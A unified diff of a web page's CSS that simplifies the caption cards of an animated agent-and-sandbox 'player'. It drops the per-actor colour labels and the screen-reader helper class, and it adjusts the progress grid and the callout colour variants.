@@ -463,7 +463,7 @@
   .pl-head { display: flex; flex-wrap: wrap; align-items: center; justify-content: flex-start; gap: 10px 28px; position: sticky; top: 48px; z-index: 8; background: var(--paper); margin: calc(-1 * clamp(14px, 1.6vw, 22px)) calc(-1 * clamp(14px, 1.6vw, 22px)) 0; padding: clamp(10px, 1.2vw, 16px) clamp(14px, 1.6vw, 22px) 8px; }
   .pl-head h2 { margin: 0; font-family: var(--display); font-weight: var(--w-dh); font-size: calc(clamp(24px, 2.8vw, 38px) * var(--h-scale)); letter-spacing: var(--h-ls); }
   /* progress: a dash per step, grouped by chapter */
-  .pl-prog { display: grid; grid-template-columns: repeat(6, minmax(0, 1fr)); gap: 4px clamp(8px, 1.3vw, 22px); }
+  .pl-prog { display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 4px clamp(8px, 1.3vw, 22px); }
   .pl-grp { display: flex; flex-direction: column; min-width: 0; }
   .page .pl-chap {
     all: unset; box-sizing: border-box; cursor: pointer; flex: 1; padding: 3px 0;
@@ -477,7 +477,6 @@
     .page .pl-chap { text-align: center; }
   }
   @media (max-width: 760px) {
-    .pl-prog { grid-template-columns: repeat(3, minmax(0, 1fr)); row-gap: 0; }
     .page .pl-chap { font-size: clamp(12px, 3.3vw, 14px); min-height: 28px; }
   }
   .pl-dashes { display: flex; gap: 4px; }
@@ -522,7 +521,6 @@
   .pl-cap > .pl-card { align-self: end; }
   .pl-card.on { opacity: 1; transform: none; }
   .pl-card.on { pointer-events: auto; cursor: text; -webkit-user-select: text; user-select: text; }
-  .pl-sr { -webkit-user-select: none; user-select: none; }
   /* what the sandbox image ships and has run: an inset callout with small coloured badges */
   .pl-also { margin-top: 12px; padding: 9px 12px 10px; border-radius: 9px; background: color-mix(in srgb, currentColor 4.5%, transparent); border: 1px solid color-mix(in srgb, currentColor 13%, transparent); opacity: 0; transition: opacity .35s ease-out .22s; }
   .pl-card.on .pl-also { opacity: 1; }
@@ -533,19 +531,9 @@
   :root[data-theme="dark"] #player[data-callout="paper"] .pl-bg { background: rgb(255 255 255 / .66); }
   .pl-lg { flex: none; height: 13.5px; width: 13.5px; display: block; }
   @media (prefers-reduced-motion: reduce) { .pl-also { transition: none; } }
-  /* one callout for both captions: a glassy card laid over the scene, with the actor of the beat in a small label */
+  /* Shared caption card for the host and sandbox */
   .pl-card { --a: var(--brand); position: relative; padding: 11px 18px 12px 19px; border-radius: 16px; -webkit-backdrop-filter: blur(14px) saturate(1.4); backdrop-filter: blur(14px) saturate(1.4); }
   .pl-card::after { content: ""; position: absolute; left: 0; top: 12px; bottom: 12px; width: 3px; border-radius: 0 3px 3px 0; background: var(--a); }
-
-
-
-  .pl-card[data-a="you"] { --a: #8c3219; } .pl-card[data-a="agent"] { --a: #2f6f98; } .pl-card[data-a="host"] { --a: #3f7d4d; } .pl-card[data-a="tracker"] { --a: #a56a12; }
-  .pl-card .pl-hwho, .pl-card .pl-who { display: flex; align-items: center; gap: 7px; margin-bottom: 7px; font: 600 11.5px/1 var(--sans); letter-spacing: .02em; text-transform: none; color: color-mix(in srgb, var(--ink2) 78%, transparent); }
-  .pl-card .pl-hwho::before, .pl-card .pl-who::before { content: ""; flex: none; width: 8px; height: 8px; border-radius: 50%; background: var(--a); }
-  .pl-w { opacity: 0; transition: opacity .16s ease-out; }
-  .pl-w.on, .pl-now .pl-w { opacity: 1; }
-  .pl-now .pl-w { transition: none; }
-  .pl-sr { position: absolute; width: 1px; height: 1px; overflow: hidden; clip-path: inset(50%); white-space: nowrap; }
   .pl-hcap p { margin: 0; font-family: var(--display); font-weight: 400; font-size: clamp(16px, 1.5vw, 21px); line-height: 1.22; letter-spacing: -0.01em; color: var(--ink); text-wrap: balance; }
   .pl-host, .pl-vscroll { transition: opacity .5s var(--ease), filter .5s var(--ease); }
   @media (max-width: 1200px) and (min-width: 861px) { .pl-under { min-height: 112px; } .pl-hcap p { font-size: 15.5px; } }
@@ -593,7 +581,7 @@
   .pl-ok { color: #93c59a; }
   .pl-held { color: #e8b15d; }
   @media (max-width: 1200px) and (min-width: 861px) { .pl-what { display: inline-block; max-width: 24ch; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; vertical-align: bottom; } }
-  .pl-stage[data-shot="solo"] .pl-what { display: inline-block; max-width: 24ch; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; vertical-align: bottom; }
+  .pl-stage[data-shot="solo"] .pl-what { display: inline-block; max-width: 24ch; overflow: hidden; text-overflow: ellipsis; white-space: pre; vertical-align: bottom; }
   .pl-cur { display: inline-block; width: .55em; height: 1.1em; margin-left: 1px; vertical-align: -.18em; background: var(--on-card); opacity: .8; animation: plblink 1s steps(2) infinite; }
   @keyframes plblink { 50% { opacity: 0; } }
   .pl-file { flex: none; max-height: 0; border-width: 0; overflow: hidden; opacity: 0; transform: translateY(6px); transition: opacity .4s var(--ease), transform .4s var(--ease), max-height .4s var(--ease); --p: color-mix(in srgb, var(--c) 76%, var(--on-card)); }
@@ -625,7 +613,6 @@
   .pl-vin.focus .vl.hi { opacity: 1; background: color-mix(in srgb, var(--brand) 9%, transparent); border-left-color: var(--brand); }
   .pl-cap { position: absolute; left: 0; right: 0; bottom: 0; z-index: 2; padding: 0 clamp(14px, 2vw, 26px) clamp(14px, 1.8vw, 22px); display: grid; pointer-events: none; }
 
-  .pl-who { display: block; margin-bottom: 8px; font: 700 11.5px/1 var(--sans); letter-spacing: .16em; text-transform: uppercase; color: var(--brand); }
   .pl-cap p { margin: 0; max-width: 28em; font-family: var(--display); font-weight: 400; font-size: clamp(17px, 1.7vw, 23px); line-height: 1.24; letter-spacing: -0.012em; color: var(--vm-fg); text-wrap: balance; }
   /* the callout's surface, two variants chosen by ?callout=clear|smoke on the page's address (default clear) */
   .pl-card p { color: inherit; }
@@ -633,8 +620,6 @@
   [data-callout="clear"] .pl-card { background: linear-gradient(color-mix(in srgb, var(--a) 6%, transparent), color-mix(in srgb, var(--a) 6%, transparent)), rgb(255 255 255 / .16); border: 1px solid rgb(50 34 26 / .34); box-shadow: 0 16px 34px -12px rgb(30 18 10 / .45), 0 2px 6px rgb(30 18 10 / .22); }
   [data-callout="clear"] .pl-cap .pl-card { background: linear-gradient(color-mix(in srgb, var(--a) 11%, transparent), color-mix(in srgb, var(--a) 11%, transparent)), rgb(250 245 240 / .62); }
   [data-callout="smoke"] .pl-card { --ink2: #f4f2ee; background: rgb(36 39 48 / .72); border: 1px solid rgb(255 255 255 / .26); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .6), 0 2px 6px rgb(0 0 0 / .3); }
-  [data-callout="smoke"] .pl-card[data-a="you"] { --a: #f2926f; } [data-callout="smoke"] .pl-card[data-a="agent"] { --a: #82bde0; } [data-callout="smoke"] .pl-card[data-a="host"] { --a: #82cc90; } [data-callout="smoke"] .pl-card[data-a="tracker"] { --a: #ebb865; }
-  [data-callout="smoke"] .pl-card .pl-hwho, [data-callout="smoke"] .pl-card .pl-who { color: rgb(255 255 255 / .78); }
   [data-callout="smoke"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(255 255 255 / .32); color: #f4f2ee; }
   [data-callout="smoke"] .pl-card .pl-capt svg { color: #f2926f; }
   [data-callout="smoke"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
@@ -645,8 +630,6 @@
     .pl-stage[data-shot="solo"] .pl-under { position: static; min-height: 0; height: 0; pointer-events: none; }
     .pl-stage[data-shot="solo"] .pl-hcap { left: 54%; right: 2%; top: var(--cy, 0px); transition: top .45s ease; }
   .pl-stage[data-shot="solo"] .pl-hcap .pl-card { --ink2: #f4f2ee; background: rgb(36 39 48 / .72); border: 1px solid rgb(255 255 255 / .26); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .6), 0 2px 6px rgb(0 0 0 / .3); }
-  .pl-stage[data-shot="solo"] .pl-hcap .pl-card[data-a="you"] { --a: #f2926f; } .pl-stage[data-shot="solo"] .pl-hcap .pl-card[data-a="agent"] { --a: #82bde0; } .pl-stage[data-shot="solo"] .pl-hcap .pl-card[data-a="host"] { --a: #82cc90; } .pl-stage[data-shot="solo"] .pl-hcap .pl-card[data-a="tracker"] { --a: #ebb865; }
-  .pl-stage[data-shot="solo"] .pl-hcap .pl-card .pl-hwho, .pl-stage[data-shot="solo"] .pl-hcap .pl-card .pl-who { color: rgb(255 255 255 / .78); }
   .pl-stage[data-shot="solo"] .pl-hcap .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(255 255 255 / .32); color: #f4f2ee; }
   .pl-stage[data-shot="solo"] .pl-hcap .pl-card .pl-capt svg { color: #f2926f; }
   .pl-stage[data-shot="solo"] .pl-hcap .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
@@ -656,10 +639,8 @@
   }
   /* dark scheme: both callouts take the dark glass, light text; the sandbox window is dark too */
   :root[data-theme="dark"] [data-callout="clear"] :is(.pl-hcap, .pl-cap) .pl-card { --ink2: #f4f2ee; background: rgb(36 39 48 / .72); border: 1px solid rgb(255 255 255 / .22); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .6), 0 2px 6px rgb(0 0 0 / .3); }
-  :root[data-theme="dark"] [data-callout="clear"] :is(.pl-hcap, .pl-cap) .pl-card[data-a="you"] { --a: #f2926f; } :root[data-theme="dark"] [data-callout="clear"] :is(.pl-hcap, .pl-cap) .pl-card[data-a="agent"] { --a: #82bde0; } :root[data-theme="dark"] [data-callout="clear"] :is(.pl-hcap, .pl-cap) .pl-card[data-a="host"] { --a: #82cc90; }
   @media (prefers-color-scheme: dark) {
     :root:not([data-theme="light"]) [data-callout="clear"] :is(.pl-hcap, .pl-cap) .pl-card { --ink2: #f4f2ee; background: rgb(36 39 48 / .72); border: 1px solid rgb(255 255 255 / .22); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .6), 0 2px 6px rgb(0 0 0 / .3); }
-    :root:not([data-theme="light"]) [data-callout="clear"] :is(.pl-hcap, .pl-cap) .pl-card[data-a="you"] { --a: #f2926f; } :root:not([data-theme="light"]) [data-callout="clear"] :is(.pl-hcap, .pl-cap) .pl-card[data-a="agent"] { --a: #82bde0; } :root:not([data-theme="light"]) [data-callout="clear"] :is(.pl-hcap, .pl-cap) .pl-card[data-a="host"] { --a: #82cc90; }
   }
   /* dark scheme, the player: the agent's window is a dark surface of its own (cooler and a step lighter than the host terminal) */
   :root[data-theme="dark"] #player { --vm-bg: #272d39; --vm-fg: #ebe9e4; --vm-prompt: #f2926f; --t-sec: #6fd0c4; --t-sub: #82bde0; --t-flag: #aab0f0; --t-str: #b9d060; --t-var: #f09ac4; --t-num: #7fd4c8; }
@@ -713,35 +694,30 @@
   .pl-note.on.old { opacity: .9; }
   .pl-note.on.gone { opacity: 0; }
   .pl-note.instant { transition: none; }
-  .pl-note .pl-hwho { display: none; }
   .pl-note p { transition: opacity .14s ease-out; margin: 0; font-family: var(--display); font-weight: 400; font-size: clamp(13.5px, 1.2vw, 16.5px); line-height: 1.25; letter-spacing: -0.01em; color: inherit; text-wrap: balance; }
   .pl-stack.out .pl-note.pl-card { opacity: 0 !important; transition: opacity .2s ease-out; }
   @media (prefers-reduced-motion: reduce) { .pl-note.pl-card { transition: none !important; transform: none !important; } .pl-stack.out .pl-note.pl-card { transition: none !important; } }
   /* the older callout variants (?callout=tint|paper|smoke|clear), kept for comparison; the default is blue, below. */
-  #player[data-callout="tint"] .pl-card, #player[data-callout="tint"] .pl-card[data-a] { --a: var(--brand); --ink2: #2b170d; color: #2b170d;
+  #player[data-callout="tint"] .pl-card { --a: var(--brand); --ink2: #2b170d; color: #2b170d;
     background: color-mix(in srgb, var(--brand) 12%, rgb(255 247 240 / .95)); border: 1px solid color-mix(in srgb, var(--brand) 42%, transparent);
     box-shadow: 0 16px 34px -14px rgb(90 35 15 / .38), 0 2px 6px rgb(90 35 15 / .16); }
-  #player[data-callout="tint"] .pl-card .pl-hwho, #player[data-callout="tint"] .pl-card .pl-who { color: color-mix(in srgb, #2b170d 72%, transparent); }
   /* paper: the inverse of the page. Light page: a dark ink note with light text (tokens as on smoke). */
-  #player[data-callout="paper"] .pl-card, #player[data-callout="paper"] .pl-card[data-a] { --a: #f2926f; --ink2: #f4ecdd; color: #f4ecdd;
+  #player[data-callout="paper"] .pl-card { --a: #f2926f; --ink2: #f4ecdd; color: #f4ecdd;
     background: #23201c; border: 1px solid rgb(255 255 255 / .2); box-shadow: 0 14px 30px -14px rgb(0 0 0 / .55), 0 2px 5px rgb(0 0 0 / .2); }
-  #player[data-callout="paper"] .pl-card .pl-hwho, #player[data-callout="paper"] .pl-card .pl-who { color: rgb(244 236 221 / .75); }
   #player[data-callout="paper"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(255 255 255 / .32); color: #f4ecdd; }
   #player[data-callout="paper"] .pl-card .pl-capt svg { color: #f2926f; }
   #player[data-callout="paper"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
   #player[data-callout="paper"] .pl-card .pl-capt.held svg { color: #ebb865; }
   #player[data-callout="paper"] .pl-card .pl-lit { background: rgb(255 255 255 / .13); }
   /* dark page: a light cream note with dark ink */
-  :root[data-theme="dark"] #player[data-callout="paper"] .pl-card, :root[data-theme="dark"] #player[data-callout="paper"] .pl-card[data-a] { --a: #b4421f; --ink2: #1d1a16; color: #1d1a16; background: #f6efe3; border-color: rgb(30 20 10 / .3); }
-  :root[data-theme="dark"] #player[data-callout="paper"] .pl-card .pl-hwho, :root[data-theme="dark"] #player[data-callout="paper"] .pl-card .pl-who { color: rgb(29 26 22 / .7); }
+  :root[data-theme="dark"] #player[data-callout="paper"] .pl-card { --a: #b4421f; --ink2: #1d1a16; color: #1d1a16; background: #f6efe3; border-color: rgb(30 20 10 / .3); }
   :root[data-theme="dark"] #player[data-callout="paper"] .pl-card .pl-capt { background: color-mix(in srgb, #8c3219 10%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #8c3219 30%, transparent); color: #1d1a16; }
   :root[data-theme="dark"] #player[data-callout="paper"] .pl-card .pl-capt svg { color: #8c3219; }
   :root[data-theme="dark"] #player[data-callout="paper"] .pl-card .pl-capt.held { background: color-mix(in srgb, #d99a1e 16%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #b9770a 38%, transparent); }
   :root[data-theme="dark"] #player[data-callout="paper"] .pl-card .pl-capt.held svg { color: #a86a05; }
   :root[data-theme="dark"] #player[data-callout="paper"] .pl-card .pl-lit { background: rgb(0 0 0 / .07); }
   @media (prefers-color-scheme: dark) {
-    :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card, :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card[data-a] { --a: #b4421f; --ink2: #1d1a16; color: #1d1a16; background: #f6efe3; border-color: rgb(30 20 10 / .3); }
-    :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card .pl-hwho, :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card .pl-who { color: rgb(29 26 22 / .7); }
+    :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card { --a: #b4421f; --ink2: #1d1a16; color: #1d1a16; background: #f6efe3; border-color: rgb(30 20 10 / .3); }
     :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card .pl-capt { background: color-mix(in srgb, #8c3219 10%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #8c3219 30%, transparent); color: #1d1a16; }
     :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card .pl-capt svg { color: #8c3219; }
     :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card .pl-capt.held { background: color-mix(in srgb, #d99a1e 16%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #b9770a 38%, transparent); }
@@ -749,18 +725,16 @@
     :root:not([data-theme="light"]) #player[data-callout="paper"] .pl-card .pl-lit { background: rgb(0 0 0 / .07); }
   }
   /* dark page: tint is a deep warm fill with a warm off-white text */
-  :root[data-theme="dark"] #player[data-callout="tint"] .pl-card, :root[data-theme="dark"] #player[data-callout="tint"] .pl-card[data-a] { --ink2: #f8ede4; color: #f8ede4;
+  :root[data-theme="dark"] #player[data-callout="tint"] .pl-card { --ink2: #f8ede4; color: #f8ede4;
     background: color-mix(in srgb, var(--brand) 20%, rgb(26 24 28 / .86)); border: 1px solid color-mix(in srgb, var(--brand) 58%, transparent); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .62), 0 2px 6px rgb(0 0 0 / .32); }
-  :root[data-theme="dark"] #player[data-callout="tint"] .pl-card .pl-hwho, :root[data-theme="dark"] #player[data-callout="tint"] .pl-card .pl-who { color: #f1c7b0; }
   :root[data-theme="dark"] #player[data-callout="tint"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(255 214 190 / .4); color: #f8ede4; }
   :root[data-theme="dark"] #player[data-callout="tint"] .pl-card .pl-capt svg { color: #ffb089; }
   :root[data-theme="dark"] #player[data-callout="tint"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
   :root[data-theme="dark"] #player[data-callout="tint"] .pl-card .pl-capt.held svg { color: #ebb865; }
   :root[data-theme="dark"] #player[data-callout="tint"] .pl-card .pl-lit { background: rgb(255 255 255 / .13); }
   @media (prefers-color-scheme: dark) {
-    :root:not([data-theme="light"]) #player[data-callout="tint"] .pl-card, :root:not([data-theme="light"]) #player[data-callout="tint"] .pl-card[data-a] { --ink2: #f8ede4; color: #f8ede4;
+    :root:not([data-theme="light"]) #player[data-callout="tint"] .pl-card { --ink2: #f8ede4; color: #f8ede4;
       background: color-mix(in srgb, var(--brand) 20%, rgb(26 24 28 / .86)); border: 1px solid color-mix(in srgb, var(--brand) 58%, transparent); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .62), 0 2px 6px rgb(0 0 0 / .32); }
-    :root:not([data-theme="light"]) #player[data-callout="tint"] .pl-card .pl-hwho, :root:not([data-theme="light"]) #player[data-callout="tint"] .pl-card .pl-who { color: #f1c7b0; }
     :root:not([data-theme="light"]) #player[data-callout="tint"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(255 214 190 / .4); color: #f8ede4; }
     :root:not([data-theme="light"]) #player[data-callout="tint"] .pl-card .pl-capt svg { color: #ffb089; }
     :root:not([data-theme="light"]) #player[data-callout="tint"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
@@ -770,69 +744,61 @@
 
 
   /* blue, violet, teal: cool notes that do not read as a warning (default: blue). Held tokens keep their amber. */
-  #player[data-callout="blue"] .pl-card, #player[data-callout="blue"] .pl-card[data-a] { --a: #4a74a8; --ink2: #142030; color: #142030;
+  #player[data-callout="blue"] .pl-card { --a: #4a74a8; --ink2: #142030; color: #142030;
     background: color-mix(in srgb, #4a6f9c 11%, rgb(244 247 251 / .96)); border: 1px solid color-mix(in srgb, #4a6f9c 40%, transparent); box-shadow: 0 16px 34px -14px rgb(20 40 70 / .38), 0 2px 6px rgb(20 40 70 / .16); }
-  #player[data-callout="blue"] .pl-card .pl-hwho, #player[data-callout="blue"] .pl-card .pl-who { color: color-mix(in srgb, #142030 72%, transparent); }
   #player[data-callout="blue"] .pl-card .pl-capt { background: color-mix(in srgb, #4a6f9c 12%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #4a6f9c 42%, transparent); color: #142030; }
   #player[data-callout="blue"] .pl-card .pl-capt svg { color: #4a74a8; }
   #player[data-callout="blue"] .pl-card .pl-capt.held { background: color-mix(in srgb, #d99a1e 16%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #b9770a 40%, transparent); }
   #player[data-callout="blue"] .pl-card .pl-capt.held svg { color: #a86a05; }
   #player[data-callout="blue"] .pl-card .pl-lit { background: rgb(0 0 0 / .07); }
-  :root[data-theme="dark"] #player[data-callout="blue"] .pl-card, :root[data-theme="dark"] #player[data-callout="blue"] .pl-card[data-a] { --a: #8db4e2; --ink2: #ebf2fb; color: #ebf2fb;
+  :root[data-theme="dark"] #player[data-callout="blue"] .pl-card { --a: #8db4e2; --ink2: #ebf2fb; color: #ebf2fb;
     background: color-mix(in srgb, #5d88ba 22%, rgb(22 27 35 / .9)); border: 1px solid color-mix(in srgb, #5d88ba 58%, transparent); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .62), 0 2px 6px rgb(0 0 0 / .32); }
-  :root[data-theme="dark"] #player[data-callout="blue"] .pl-card .pl-hwho, :root[data-theme="dark"] #player[data-callout="blue"] .pl-card .pl-who { color: #b9cde6; }
   :root[data-theme="dark"] #player[data-callout="blue"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(188 214 245 / .38); color: #ebf2fb; }
   :root[data-theme="dark"] #player[data-callout="blue"] .pl-card .pl-capt svg { color: #8db4e2; }
   :root[data-theme="dark"] #player[data-callout="blue"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
   :root[data-theme="dark"] #player[data-callout="blue"] .pl-card .pl-capt.held svg { color: #ebb865; }
   :root[data-theme="dark"] #player[data-callout="blue"] .pl-card .pl-lit { background: rgb(255 255 255 / .13); }
   @media (prefers-color-scheme: dark) {
-    :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card, :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card[data-a] { --a: #8db4e2; --ink2: #ebf2fb; color: #ebf2fb;
+    :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card { --a: #8db4e2; --ink2: #ebf2fb; color: #ebf2fb;
       background: color-mix(in srgb, #5d88ba 22%, rgb(22 27 35 / .9)); border: 1px solid color-mix(in srgb, #5d88ba 58%, transparent); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .62), 0 2px 6px rgb(0 0 0 / .32); }
-    :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card .pl-hwho, :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card .pl-who { color: #b9cde6; }
     :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(188 214 245 / .38); color: #ebf2fb; }
     :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card .pl-capt svg { color: #8db4e2; }
     :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
     :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card .pl-capt.held svg { color: #ebb865; }
     :root:not([data-theme="light"]) #player[data-callout="blue"] .pl-card .pl-lit { background: rgb(255 255 255 / .13); }
   }
-  #player[data-callout="violet"] .pl-card, #player[data-callout="violet"] .pl-card[data-a] { --a: #6f62b8; --ink2: #1d1833; color: #1d1833;
+  #player[data-callout="violet"] .pl-card { --a: #6f62b8; --ink2: #1d1833; color: #1d1833;
     background: color-mix(in srgb, #6a5fa8 11%, rgb(246 245 251 / .96)); border: 1px solid color-mix(in srgb, #6a5fa8 40%, transparent); box-shadow: 0 16px 34px -14px rgb(40 30 80 / .38), 0 2px 6px rgb(40 30 80 / .16); }
-  #player[data-callout="violet"] .pl-card .pl-hwho, #player[data-callout="violet"] .pl-card .pl-who { color: color-mix(in srgb, #1d1833 72%, transparent); }
   #player[data-callout="violet"] .pl-card .pl-capt { background: color-mix(in srgb, #6a5fa8 12%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #6a5fa8 42%, transparent); color: #1d1833; }
   #player[data-callout="violet"] .pl-card .pl-capt svg { color: #6f62b8; }
   #player[data-callout="violet"] .pl-card .pl-capt.held { background: color-mix(in srgb, #d99a1e 16%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #b9770a 40%, transparent); }
   #player[data-callout="violet"] .pl-card .pl-capt.held svg { color: #a86a05; }
   #player[data-callout="violet"] .pl-card .pl-lit { background: rgb(0 0 0 / .07); }
-  :root[data-theme="dark"] #player[data-callout="violet"] .pl-card, :root[data-theme="dark"] #player[data-callout="violet"] .pl-card[data-a] { --a: #aa9fe8; --ink2: #f0edfb; color: #f0edfb;
+  :root[data-theme="dark"] #player[data-callout="violet"] .pl-card { --a: #aa9fe8; --ink2: #f0edfb; color: #f0edfb;
     background: color-mix(in srgb, #8a7ed0 22%, rgb(25 23 36 / .9)); border: 1px solid color-mix(in srgb, #8a7ed0 58%, transparent); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .62), 0 2px 6px rgb(0 0 0 / .32); }
-  :root[data-theme="dark"] #player[data-callout="violet"] .pl-card .pl-hwho, :root[data-theme="dark"] #player[data-callout="violet"] .pl-card .pl-who { color: #cdc6ee; }
   :root[data-theme="dark"] #player[data-callout="violet"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(212 204 245 / .38); color: #f0edfb; }
   :root[data-theme="dark"] #player[data-callout="violet"] .pl-card .pl-capt svg { color: #aa9fe8; }
   :root[data-theme="dark"] #player[data-callout="violet"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
   :root[data-theme="dark"] #player[data-callout="violet"] .pl-card .pl-capt.held svg { color: #ebb865; }
   :root[data-theme="dark"] #player[data-callout="violet"] .pl-card .pl-lit { background: rgb(255 255 255 / .13); }
   @media (prefers-color-scheme: dark) {
-    :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card, :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card[data-a] { --a: #aa9fe8; --ink2: #f0edfb; color: #f0edfb;
+    :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card { --a: #aa9fe8; --ink2: #f0edfb; color: #f0edfb;
       background: color-mix(in srgb, #8a7ed0 22%, rgb(25 23 36 / .9)); border: 1px solid color-mix(in srgb, #8a7ed0 58%, transparent); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .62), 0 2px 6px rgb(0 0 0 / .32); }
-    :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card .pl-hwho, :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card .pl-who { color: #cdc6ee; }
     :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(212 204 245 / .38); color: #f0edfb; }
     :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card .pl-capt svg { color: #aa9fe8; }
     :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card .pl-capt.held { background: rgb(235 184 101 / .2); box-shadow: inset 0 0 0 1px rgb(235 184 101 / .6); }
     :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card .pl-capt.held svg { color: #ebb865; }
     :root:not([data-theme="light"]) #player[data-callout="violet"] .pl-card .pl-lit { background: rgb(255 255 255 / .13); }
   }
-  #player[data-callout="teal"] .pl-card, #player[data-callout="teal"] .pl-card[data-a] { --a: #2f858c; --ink2: #0e2326; color: #0e2326;
+  #player[data-callout="teal"] .pl-card { --a: #2f858c; --ink2: #0e2326; color: #0e2326;
     background: color-mix(in srgb, #2f7f86 11%, rgb(243 249 249 / .96)); border: 1px solid color-mix(in srgb, #2f7f86 40%, transparent); box-shadow: 0 16px 34px -14px rgb(10 50 55 / .38), 0 2px 6px rgb(10 50 55 / .16); }
-  #player[data-callout="teal"] .pl-card .pl-hwho, #player[data-callout="teal"] .pl-card .pl-who { color: color-mix(in srgb, #0e2326 72%, transparent); }
   #player[data-callout="teal"] .pl-card .pl-capt { background: color-mix(in srgb, #2f7f86 12%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #2f7f86 42%, transparent); color: #0e2326; }
   #player[data-callout="teal"] .pl-card .pl-capt svg { color: #2f858c; }
   #player[data-callout="teal"] .pl-card .pl-capt.held { background: color-mix(in srgb, #d99a1e 16%, transparent); box-shadow: inset 0 0 0 1px color-mix(in srgb, #b9770a 40%, transparent); }
   #player[data-callout="teal"] .pl-card .pl-capt.held svg { color: #a86a05; }
   #player[data-callout="teal"] .pl-card .pl-lit { background: rgb(0 0 0 / .07); }
-  :root[data-theme="dark"] #player[data-callout="teal"] .pl-card, :root[data-theme="dark"] #player[data-callout="teal"] .pl-card[data-a] { --a: #6cc3c6; --ink2: #e6f5f5; color: #e6f5f5;
+  :root[data-theme="dark"] #player[data-callout="teal"] .pl-card { --a: #6cc3c6; --ink2: #e6f5f5; color: #e6f5f5;
     background: color-mix(in srgb, #4aa3aa 22%, rgb(20 28 30 / .9)); border: 1px solid color-mix(in srgb, #4aa3aa 58%, transparent); box-shadow: 0 16px 34px -12px rgb(0 0 0 / .62), 0 2px 6px rgb(0 0 0 / .32); }
-  :root[data-theme="dark"] #player[data-callout="teal"] .pl-card .pl-hwho, :root[data-theme="dark"] #player[data-callout="teal"] .pl-card .pl-who { color: #a9d3d5; }
   :root[data-theme="dark"] #player[data-callout="teal"] .pl-card .pl-capt { background: rgb(255 255 255 / .10); box-shadow: inset 0 0 0 1px rgb(184 232 234 / .38); color: #e6f5f5; }
   :root[data-theme="dark"] #player[data-callout="teal"] .pl-card .pl-capt svg { color: #6cc3c6; }
